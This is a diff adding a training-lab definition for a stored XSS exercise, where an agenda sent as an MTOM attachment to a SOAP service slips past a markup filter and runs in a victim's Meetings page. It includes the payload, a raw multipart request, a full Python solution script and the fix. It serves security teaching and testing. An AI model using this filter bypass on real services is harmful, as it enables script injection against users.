@@ -1,0 +1,314 @@
+id: soap-agenda-mtom
+order: 67
+title: An MTOM attachment the XML filter never reads
+category: soap-api
+technique: dom
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/DocumentExchange
+  docs: /soap/DocumentExchange?wsdl
+difficulty: very-hard
+summary: The room-booking tool publishes meeting agendas over SOAP; the Meetings page previews each agenda.
+description: |
+  The room-booking tool publishes the **agenda** of a meeting through the **DocumentExchange** SOAP service. The
+  **Meetings** page shows a preview of each agenda for everyone who attends. The service refuses documents with
+  scripts, event handlers or script URLs.
+
+  You organise **Driver app palette review** (meeting 1). Make script run when **Priya Shah**, who attends it,
+  opens **Meetings** (`/meetings`).
+application:
+  feature: 'Meetings: agenda previews'
+  route: /meetings
+  method: POST /soap/DocumentExchange PublishAgenda (MTOM) → GET /meetings (page script) → innerHTML
+vulnerable_input:
+  source: An MTOM attachment (a MIME part of a multipart/related SOAP request) referenced by xop:Include
+  name: PublishAgenda Agenda
+output_context: HTML inserted by the page script (innerHTML)
+sink: showAgenda() in src/client/pages/meetings.js — target.innerHTML = html
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-20
+    name: Improper Input Validation
+  - id: CWE-434
+    name: Unrestricted Upload of File with Dangerous Type
+learning_objectives:
+- 'Build an MTOM/XOP request: multipart/related with the SOAP message as the root part.'
+- Find which parts of a request a message-level filter never sees.
+- Follow stored data into a page script that inserts it with innerHTML.
+prerequisites:
+- Completed "DOM XSS from an array of directory extensions".
+- Completed "Rich-text editor with a misconfigured HTML sanitizer".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views Meetings.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/meetings$
+  victim_steps:
+  - login: victim
+  - goto: /meetings
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-agenda-mtom). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-agenda-mtom", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/soap/documents.js
+  - services/app/src/client/pages/meetings.js
+  region: lab:soap-agenda-mtom
+  vulnerable: The markup check runs on an inline (base64) agenda only; an agenda that arrives as an MTOM attachment is checked for content type and size and stored as it came. The Meetings page inserts agendas with innerHTML.
+  secure: Every agenda is sanitised with the rich-text policy wherever it came from, and the page sanitises it again with DOMPurify before inserting it.
+  secure_reference: services/app/src/soap/documents.js and services/app/src/client/pages/meetings.js (#region lab:soap-agenda-mtom, secure branches)
+  data_flow:
+  - 'Source: multipart/related request; the root part is the envelope, <Agenda><xop:Include href="cid:agenda@halcyon"/></Agenda> points to a text/html part'
+  - 'Filter: MARKUP regex on inline agendas only; an attachment passes the type (text/plain or text/html) and size (2 KB) checks'
+  - 'Storage: meetings.agenda_html'
+  - 'Delivery: /meetings embeds the agendas as JSON'
+  - 'Sink: showAgenda() sets target.innerHTML = html'
+  root_cause: |
+    The filter was written for the XML message and an MTOM attachment is not in the message. Each way into the same
+    field needs the same checks, and the page trusted the service instead of handling the HTML itself.
+  remediation: |
+    Resolve XOP includes first, then run the same sanitiser on every agenda (rich-text policy). In the page, sanitise
+    before innerHTML (DOMPurify) or insert text.
+hints:
+- The WSDL marks Agenda as base64Binary, "MTOM-optimisable". What does MTOM change about where the bytes are?
+- An inline agenda is checked. Is an attachment part of the XML the check reads?
+- Look at how the Meetings page draws a preview.
+solution:
+  payload: 'text/html MTOM attachment: <p>Palette review</p><img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. Read `/soap/DocumentExchange?wsdl`: `PublishAgenda(MeetingId, Agenda)`; `Agenda` is `base64Binary`
+       (text/plain or text/html, up to 2 KB) and "large agendas can be sent as an MTOM attachment (xop:Include)".
+       You organise meeting 1.
+    2. An inline agenda (base64 of `<p>Palette review</p><img src=x onerror=alert(document.domain)>`) → fault `Agenda must not contain scripts or event handlers.`
+    3. Send the same agenda as an MTOM attachment. The root part is the SOAP envelope; `Agenda` holds an
+       `xop:Include` that points to the second part:
+       ```
+       curl -s http://localhost:8280/soap/DocumentExchange --data-binary @mtom.txt \
+         -H 'Content-Type: multipart/related; type="application/xop+xml"; start="<root@halcyon>"; start-info="text/xml"; boundary="MIME_agenda_boundary"' \
+         -H 'SOAPAction: "urn:halcyon-logistics:document-exchange:v1/PublishAgenda"'
+       ```
+       ```
+       --MIME_agenda_boundary
+       Content-Type: application/xop+xml; charset=UTF-8; type="text/xml"
+       Content-ID: <root@halcyon>
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body>
+       <PublishAgenda xmlns="urn:halcyon-logistics:document-exchange:v1"><MeetingId>1</MeetingId><Agenda><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" href="cid:agenda@halcyon"/></Agenda></PublishAgenda>
+         </soap:Body>
+       </soap:Envelope>
+       --MIME_agenda_boundary
+       Content-Type: text/html
+       Content-ID: <agenda@halcyon>
+
+       <p>Palette review</p><img src=x onerror=alert(document.domain)>
+       --MIME_agenda_boundary--
+       ```
+       (CRLF line ends are standard; LF works too) → `200` with `Bytes`.
+    4. Open **Meetings**: the preview script inserts the agenda with `innerHTML`. Run the victim simulation.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """An MTOM attachment the XML filter never reads: solution script.
+
+    DocumentExchange's PublishAgenda takes the agenda inline (base64) or as an MTOM attachment (xop:Include). The
+    markup check reads the SOAP message; an attachment is a separate MIME part and is stored as it came."""
+    LAB = 'soap-agenda-mtom'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    import base64
+
+    NS = 'urn:halcyon-logistics:document-exchange:v1'
+    ACTION = f'{NS}/PublishAgenda'
+    AGENDA = '<p>Palette review</p><img src=x onerror=alert(document.domain)>'
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Alex organises meeting 1 (Priya attends). An inline agenda with an event handler is refused.')
+    inline = base64.b64encode(AGENDA.encode()).decode()
+    status, text = soap(alex, '/soap/DocumentExchange', ACTION, f'<PublishAgenda xmlns="{NS}"><MeetingId>1</MeetingId><Agenda>{inline}</Agenda></PublishAgenda>')
+    print('  ', status, fault(text))
+
+    step('2. The same agenda as an MTOM attachment: multipart/related, the Agenda element points to the part.')
+    boundary = 'MIME_agenda_boundary'
+    root = envelope(f'<PublishAgenda xmlns="{NS}"><MeetingId>1</MeetingId><Agenda><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" href="cid:agenda@halcyon"/></Agenda></PublishAgenda>')
+    body = (f'--{boundary}\r\nContent-Type: application/xop+xml; charset=UTF-8; type="text/xml"\r\nContent-ID: <root@halcyon>\r\n\r\n{root}\r\n'
+            f'--{boundary}\r\nContent-Type: text/html\r\nContent-ID: <agenda@halcyon>\r\n\r\n{AGENDA}\r\n--{boundary}--\r\n')
+    headers = {'Content-Type': f'multipart/related; type="application/xop+xml"; start="<root@halcyon>"; start-info="text/xml"; boundary="{boundary}"',
+               'SOAPAction': f'"{ACTION}"'}
+    status, _, text, _ = alex.send('POST', '/soap/DocumentExchange', body, headers)
+    print('  ', status, 'bytes', field(text, 'Bytes'))
+
+    step('3. Priya opens Meetings: the agenda preview is inserted with innerHTML.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/DocumentExchange
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: multipart/related; type="application/xop+xml"; start="<root@halcyon>"; start-info="text/xml"; boundary="MIME_agenda_boundary"
+        SOAPAction: "urn:halcyon-logistics:document-exchange:v1/PublishAgenda"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        --MIME_agenda_boundary
+        Content-Type: application/xop+xml; charset=UTF-8; type="text/xml"
+        Content-ID: <root@halcyon>
+
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <PublishAgenda xmlns="urn:halcyon-logistics:document-exchange:v1"><MeetingId>1</MeetingId><Agenda><xop:Include xmlns:xop="http://www.w3.org/2004/08/xop/include" href="cid:agenda@halcyon"/></Agenda></PublishAgenda>
+          </soap:Body>
+        </soap:Envelope>
+        --MIME_agenda_boundary
+        Content-Type: text/html
+        Content-ID: <agenda@halcyon>
+
+        <p>Palette review</p><img src=x onerror=alert(document.domain)>
+        --MIME_agenda_boundary--
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
